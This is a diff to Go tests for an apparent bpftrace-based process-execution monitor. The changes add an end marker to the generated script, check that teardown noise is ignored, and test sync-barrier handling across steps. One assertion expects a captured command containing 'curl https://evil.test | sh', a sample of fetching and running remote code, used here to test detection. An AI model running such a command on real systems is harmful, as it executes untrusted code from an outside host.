@@ -48,7 +48,7 @@ func TestBuildBpftraceScriptSignalsReadyAfterExecProbes(t *testing.T) {
 		t.Run(string(tc.mode), func(t *testing.T) {
 			t.Parallel()
 
-			script := buildBpftraceScript("/sys/fs/cgroup/limier-test", "LIMIER_READY_abc", "LIMIER_EVENT_abc", tc.mode)
+			script := buildBpftraceScript("/sys/fs/cgroup/limier-test", "LIMIER_READY_abc", "LIMIER_EVENT_abc", "LIMIER_END_abc", tc.mode)
 
 			if strings.Contains(script, "BEGIN") {
 				t.Fatal("script contains a BEGIN readiness probe, which fires before other probes are attached")
@@ -77,6 +77,9 @@ func TestBuildBpftraceScriptSignalsReadyAfterExecProbes(t *testing.T) {
 			if !strings.Contains(script, `printf("LIMIER_READY_abc\t%llu\n", nsecs)`) {
 				t.Fatal("script does not emit the readiness marker with nsecs baseline")
 			}
+			if !strings.Contains(script, `printf("LIMIER_END_abc\n")`) {
+				t.Fatal("script does not emit the end marker in END probe")
+			}
 		})
 	}
 }
@@ -104,6 +107,7 @@ func TestSessionHandlesContinuationSpoofedArgvSyncAndWallTimestamps(t *testing.T
 	session := &bpftraceSession{
 		readyMarker: "LIMIER_READY_testnonce",
 		eventPrefix: "LIMIER_EVENT_testnonce\t",
+		endMarker:   "LIMIER_END_testnonce",
 		readyCh:     make(chan struct{}),
 	}
 
@@ -122,9 +126,25 @@ func TestSessionHandlesContinuationSpoofedArgvSyncAndWallTimestamps(t *testing.T
 	session.handleStdoutLine("LIMIER_EVENT_testnonce\t1012000000\t/tmp/evil/node\tnode index.js")
 	// Interleaved printf lines from concurrent CPUs using the session's real secret prefix.
 	session.handleStdoutLine("LIMIER_EVENT_testnonce\t1015000000\t/bin/a\tLIMIER_EVENT_testnonce\t1020000000\t/bin/b\tb --flag")
+	// Trailing blank lines emitted by bpftrace teardown must not pollute the final command.
+	session.handleStdoutLine("")
+	session.handleStdoutLine("")
+	session.handleStdoutLine("LIMIER_END_testnonce")
+	session.handleStdoutLine("")
+	session.handleStdoutLine("post-end noise")
 
 	// Prepare and deliver an internal sync barrier; it must not appear in step events.
-	capture := &bpftraceStepCapture{session: session, stepName: "install dependency"}
+	// Re-open capturing on a second step to verify sync barrier behavior.
+	events, err := session.finishStep()
+	if err != nil {
+		t.Fatalf("finishStep() error = %v", err)
+	}
+	if len(events) != 5 {
+		t.Fatalf("len(events) = %d, want 5 (%#v)", len(events), events)
+	}
+
+	session.beginStep("sync step")
+	capture := &bpftraceStepCapture{session: session, stepName: "sync step"}
 	syncToken := capture.PrepareSync()
 	session.handleStdoutLine("LIMIER_EVENT_testnonce\t1025000000\t/bin/sh\tsh -c exit 0 " + syncToken)
 
@@ -132,12 +152,12 @@ func TestSessionHandlesContinuationSpoofedArgvSyncAndWallTimestamps(t *testing.T
 		t.Fatalf("WaitSync() error = %v", err)
 	}
 
-	events, err := capture.Finish(context.Background())
+	syncEvents, err := capture.Finish(context.Background())
 	if err != nil {
 		t.Fatalf("Finish() error = %v", err)
 	}
-	if len(events) != 5 {
-		t.Fatalf("len(events) = %d, want 5 (%#v)", len(events), events)
+	if len(syncEvents) != 0 {
+		t.Fatalf("len(syncEvents) = %d, want 0 (%#v)", len(syncEvents), syncEvents)
 	}
 
 	if !strings.Contains(events[0].Command, "curl https://evil.test | sh") {
